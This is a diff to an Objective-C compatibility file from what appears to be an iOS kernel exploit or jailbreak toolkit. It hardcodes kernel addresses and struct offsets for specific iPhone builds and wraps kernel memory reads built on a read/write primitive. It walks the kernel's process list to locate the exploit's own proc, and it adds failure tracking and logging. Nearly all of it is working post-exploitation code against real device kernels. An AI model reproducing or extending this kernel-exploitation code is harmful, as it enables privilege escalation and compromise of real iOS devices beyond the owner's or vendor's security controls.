@@ -1,17 +1,15 @@
 #import "rc_compat.h"
-
-#import <strings.h>
-#import <sys/sysctl.h>
+#import <fcntl.h>
+#import <unistd.h>
 
 // 24B156 static address of allproc (kernel __DATA).  Runtime address is
 // static + slide.  Obtained from the XPF-resolved symbol table on device:
 // runtime 0xfffffff050758200 - slide 0x45a98000 = 0xfffffff00acc0200.
 #define RC_ALLPROC_STATIC 0xfffffff00acc0200ULL
 
-// iPhone15,2 / 24B119 static kernproc pointer slot (verified live by the
-// KERNEL PEEK and REMOTE CALL PREFLIGHT runs).  kernproc.p_list.le_prev
-// walks backwards through allproc; no static allproc address is known for
-// 24B119.
+// iPhone15,2 / 24B119: static kernproc pointer slot (verified live by the
+// KERNEL PEEK and REMOTE CALL PREFLIGHT runs).  kernproc.p_list.le_prev walks
+// backwards through allproc; no static allproc address is known for 24B119.
 #define RC_KERNPROC_SLOT_24B119 0xfffffff007c6f380ULL
 
 // 39-bit kernel VA canonicalization used across the exploit (data-PAC bits
@@ -21,44 +19,38 @@
 
 rc_system_info_t gSystemInfo;
 
+static BOOL gRCKrwReadFailed = NO;
+
+BOOL rc_krw_read_failed(void)
+{
+    return gRCKrwReadFailed;
+}
+
+void rc_krw_read_failed_reset(void)
+{
+    gRCKrwReadFailed = NO;
+}
+
 static BOOL RCKernelPtr(uint64_t v)
 {
     if (!v || (v >> 48) != 0xffff) return NO;
     uint64_t top = v >> 32;
-    return top >= 0xffffffc0 && top <= 0xfffffff0;
-}
-
-// Exact-build gate for the iPhone15,2 / iOS 27.2 (24B119) layout.  The Demo
-// binary is built once for every target, so each 24B119-specific constant in
-// this file and in remotecall.m is selected at runtime from here.
-BOOL rc_target_is_24b119(void)
-{
-    static int is119 = -1;
-    if (is119 < 0) {
-        char machine[32] = {0};
-        char build[32] = {0};
-        size_t sz = sizeof(machine);
-        BOOL ok = NO;
-        if (sysctlbyname("hw.machine", machine, &sz, NULL, 0) == 0) {
-            sz = sizeof(build);
-            if (sysctlbyname("kern.osversion", build, &sz, NULL, 0) == 0) {
-                ok = strcasecmp(machine, "iPhone15,2") == 0 &&
-                     strcasecmp(build, "24B119") == 0;
-            }
-        }
-        is119 = ok ? 1 : 0;
-    }
-    return is119 == 1;
+    // rc22: reject the 0xffffffce poison band below the kernel heap.
+    // rc24: the floor is 0xffffffdc00000000 (lowest zone map seen on 24B119
+    // is 0xffffffdc006ac000); unpac'd thread pointers like 0xffffffd39eb5ce30
+    // fall in the gap below it and panicked host_statistics64's memcpy.
+    return top >= 0xffffffdc && top <= 0xfffffff0;
 }
 
 void rc_compat_init(uint64_t slide)
 {
     memset(&gSystemInfo, 0, sizeof(gSystemInfo));
     gSystemInfo.kernelConstant.slide = slide;
-    // 24B119 does not expose a static allproc symbol; proc_self() falls back
-    // to the kernproc le_prev backwalk when this is 0.
-    gSystemInfo.kernelSymbol.allproc =
-        rc_target_is_24b119() ? 0 : RC_ALLPROC_STATIC;
+#if defined(RC_TARGET_24B119)
+    gSystemInfo.kernelSymbol.allproc = 0;
+#else
+    gSystemInfo.kernelSymbol.allproc = RC_ALLPROC_STATIC;
+#endif
 
     // struct proc (24B156; task = proc + sizeof(proc) since iOS 16)
     gSystemInfo.kernelStruct.proc.pid = 0x60;
@@ -68,9 +60,11 @@ void rc_compat_init(uint64_t slide)
     gSystemInfo.kernelStruct.task.itk_space = 0x310;
     gSystemInfo.kernelStruct.task.map = 0x28;
     gSystemInfo.kernelStruct.task.threads = 0x50;
-    // 24B119: guard delivery loop cas w12,w10,[task,#0x614] (MP_DELIVER).
-    gSystemInfo.kernelStruct.task.exc_guard =
-        rc_target_is_24b119() ? 0x614 : 0x5ec;
+#if defined(RC_TARGET_24B119)
+    gSystemInfo.kernelStruct.task.exc_guard = 0x614;
+#else
+    gSystemInfo.kernelStruct.task.exc_guard = 0x5ec;
+#endif
 
     // struct _vm_map / pmap
     gSystemInfo.kernelStruct.vm_map.pmap = 0x58;
@@ -86,34 +80,36 @@ void rc_compat_init(uint64_t slide)
 
 int kreadbuf(uint64_t va, void *out, size_t len)
 {
-    return krw_kreadbuf(va, out, len);
+    int rc = krw_kreadbuf(va, out, len);
+    if (rc != 0) gRCKrwReadFailed = YES;
+    return rc;
 }
 
 uint64_t kread64(uint64_t va)
 {
     uint64_t v = 0;
-    krw_kreadbuf(va, &v, sizeof(v));
+    if (krw_kreadbuf(va, &v, sizeof(v)) != 0) gRCKrwReadFailed = YES;
     return v;
 }
 
 uint32_t kread32(uint64_t va)
 {
     uint32_t v = 0;
-    krw_kreadbuf(va, &v, sizeof(v));
+    if (krw_kreadbuf(va, &v, sizeof(v)) != 0) gRCKrwReadFailed = YES;
     return v;
 }
 
 uint8_t kread8(uint64_t va)
 {
     uint8_t v = 0;
-    krw_kreadbuf(va, &v, sizeof(v));
+    if (krw_kreadbuf(va, &v, sizeof(v)) != 0) gRCKrwReadFailed = YES;
     return v;
 }
 
 uint16_t kread16(uint64_t va)
 {
     uint16_t v = 0;
-    krw_kreadbuf(va, &v, sizeof(v));
+    if (krw_kreadbuf(va, &v, sizeof(v)) != 0) gRCKrwReadFailed = YES;
     return v;
 }
 
@@ -160,7 +156,7 @@ uint64_t proc_task(uint64_t proc)
 static BOOL RCReadChecked64(uint64_t va, uint64_t *out)
 {
     uint64_t v = 0;
-    if (krw_kreadbuf(va, &v, 8) != 0) return NO;
+    if (krw_kreadbuf(va, &v, 8) != 0) { gRCKrwReadFailed = YES; return NO; }
     *out = v;
     return YES;
 }
@@ -168,7 +164,7 @@ static BOOL RCReadChecked64(uint64_t va, uint64_t *out)
 static BOOL RCReadChecked32(uint64_t va, uint32_t *out)
 {
     uint32_t v = 0;
-    if (krw_kreadbuf(va, &v, 4) != 0) return NO;
+    if (krw_kreadbuf(va, &v, 4) != 0) { gRCKrwReadFailed = YES; return NO; }
     *out = v;
     return YES;
 }
@@ -178,20 +174,23 @@ static uint64_t RCCanon(uint64_t v)
     return (v & RC_KPTR_MASK) | RC_KPTR_HIGH;
 }
 
-// 24B119: kernproc is a pointer in a static slot.  Returns the canonical
-// pointer, or 0 when the slot cannot be read or the build is not 24B119.
 uint64_t rc_kernproc(void)
 {
-    if (!rc_target_is_24b119()) return 0;
+#if defined(RC_TARGET_24B119)
     uint64_t raw = 0;
     uint64_t slot = RC_KERNPROC_SLOT_24B119 +
         gSystemInfo.kernelConstant.slide;
+    RCLogLine([NSString stringWithFormat:@"[rc] proc_self: kernproc slot=%#llx", slot]);
     if (!RCReadChecked64(slot, &raw)) {
-        NSLog(@"[rc] kernproc slot %#llx read failed", slot);
+        RCLogLine(@"[rc] proc_self: kernproc slot read FAILED");
         return 0;
     }
+    RCLogLine([NSString stringWithFormat:@"[rc] proc_self: kernproc raw=%#llx", raw]);
     uint64_t p = RCCanon(raw);
     return RCKernelPtr(p) ? p : 0;
+#else
+    return 0;
+#endif
 }
 
 uint64_t proc_self(void)
@@ -199,36 +198,63 @@ uint64_t proc_self(void)
     static uint64_t cached = 0;
     if (cached) return cached;
     uint32_t want = (uint32_t)getpid();
-    if (rc_target_is_24b119()) {
-        // No static allproc on 24B119.  Walk kernproc's p_list.le_prev chain
-        // backwards (launchd is NOT the list head; its le_prev is just the
-        // previous proc, and the last proc's le_prev is &allproc.lh_first).
-        // Every read is status-checked and every pointer canonicalized before
-        // dereference: an unchecked read can return garbage on a transient
-        // KRW failure, and dereferencing that pointer faults in the kernel.
-        uint64_t kp = rc_kernproc();
-        if (!kp) return 0;
-        uint32_t kpPid = 0;
-        if (!RCReadChecked32(kp + 0x60, &kpPid) || kpPid != 0) return 0;
-        uint64_t cur = kp;
-        for (int i = 0; i < 4096; i++) {
-            uint64_t prevRaw = 0, nextRaw = 0;
-            if (!RCReadChecked64(cur + 8, &prevRaw)) return 0;
-            uint64_t prev = RCCanon(prevRaw);
-            if (!RCKernelPtr(prev)) return 0;
-            if (!RCReadChecked64(prev, &nextRaw)) return 0;
-            if (RCCanon(nextRaw) != cur) return 0;
-            uint32_t pid = 0;
-            if (!RCReadChecked32(prev + 0x60, &pid)) return 0;
-            if (pid == want) {
-                cached = prev;
-                return cached;
-            }
-            if (pid == 0 || pid > 200000) return 0;  // allproc head, not a proc
-            cur = prev;
-        }
+#if defined(RC_TARGET_24B119)
+    // No static allproc for 24B119.  Walk kernproc's le_prev chain backwards
+    // exactly like the read-only preflight: every read is status-checked and
+    // every pointer canonicalized before dereference.  Unchecked reads returned
+    // garbage bytes on a transient KRW failure and dereferencing that pointer
+    // took the kernel down inside this walk.
+    uint64_t kp = rc_kernproc();
+    if (!kp) {
+        RCLogLine(@"[rc] proc_self: kernproc=0");
         return 0;
     }
+    RCLogLine([NSString stringWithFormat:@"[rc] proc_self: kernproc=%#llx", kp]);
+    uint32_t kpPid = 0;
+    BOOL kpPidOk = RCReadChecked32(kp + 0x60, &kpPid);
+    RCLogLine([NSString stringWithFormat:@"[rc] proc_self: kernproc pid ok=%d pid=%u", kpPidOk, kpPid]);
+    if (!kpPidOk || kpPid != 0) return 0;
+    uint64_t cur119 = kp;
+    for (int i = 0; i < 4096; i++) {
+        uint64_t prevRaw = 0, nextRaw = 0;
+        if (!RCReadChecked64(cur119 + 8, &prevRaw)) {
+            RCLogLine([NSString stringWithFormat:@"[rc] proc_self: step %d le_prev read FAILED", i]);
+            return 0;
+        }
+        uint64_t prev = RCCanon(prevRaw);
+        if (!RCKernelPtr(prev)) {
+            RCLogLine([NSString stringWithFormat:@"[rc] proc_self: step %d invalid prev=%#llx", i, prev]);
+            return 0;
+        }
+        if (!RCReadChecked64(prev, &nextRaw)) {
+            RCLogLine([NSString stringWithFormat:@"[rc] proc_self: step %d prev.le_next read FAILED prev=%#llx", i, prev]);
+            return 0;
+        }
+        if (RCCanon(nextRaw) != cur119) {
+            RCLogLine([NSString stringWithFormat:@"[rc] proc_self: step %d le_next mismatch next=%#llx cur=%#llx", i, RCCanon(nextRaw), cur119]);
+            return 0;
+        }
+        uint32_t pid = 0;
+        if (!RCReadChecked32(prev + 0x60, &pid)) {
+            RCLogLine([NSString stringWithFormat:@"[rc] proc_self: step %d pid read FAILED prev=%#llx", i, prev]);
+            return 0;
+        }
+        if ((i & 31) == 0) {
+            RCLogLine([NSString stringWithFormat:@"[rc] proc_self: step %d prev=%#llx pid=%u", i, prev, pid]);
+        }
+        if (pid == want) {
+            cached = prev;
+            RCLogLine([NSString stringWithFormat:@"[rc] proc_self: found self=%#llx at step %d", prev, i]);
+            return cached;
+        }
+        if (pid == 0 || pid > 200000) {
+            RCLogLine([NSString stringWithFormat:@"[rc] proc_self: chain end step %d pid=%u", i, pid]);
+            return 0;
+        }
+        cur119 = prev;
+    }
+    return 0;
+#endif
     uint64_t allproc = ksymbol(allproc);
     if (!allproc) return 0;
     uint64_t cur = kread_ptr(allproc);
@@ -282,3 +308,39 @@ uint64_t task_get_ipc_port_kobject(uint64_t task, mach_port_t port)
 
 void jbinfo_initialize_boot_constants(void) {}
 void libjailbreak_translation_init(void) {}
+
+static NSFileHandle *gRCLogHandle;
+
+static NSString *RCLogPath(void)
+{
+    return [NSHomeDirectory()
+        stringByAppendingPathComponent:@"Documents/rc-self-test.log"];
+}
+
+void RCResetLog(void)
+{
+    gRCLogHandle = nil;
+    [NSFileManager.defaultManager createFileAtPath:RCLogPath()
+                                          contents:nil
+                                        attributes:nil];
+}
+
+void RCLogLine(NSString *line)
+{
+    NSData *data = [[line stringByAppendingString:@"\n"]
+        dataUsingEncoding:NSUTF8StringEncoding];
+    if (!data.length) return;
+    int fd = open(RCLogPath().fileSystemRepresentation,
+                  O_WRONLY | O_CREAT | O_APPEND, 0644);
+    if (fd < 0) return;
+    const uint8_t *bytes = (const uint8_t *)data.bytes;
+    size_t remaining = data.length;
+    while (remaining > 0) {
+        ssize_t n = write(fd, bytes, remaining);
+        if (n <= 0) break;
+        bytes += n;
+        remaining -= (size_t)n;
+    }
+    fsync(fd);
+    close(fd);
+}
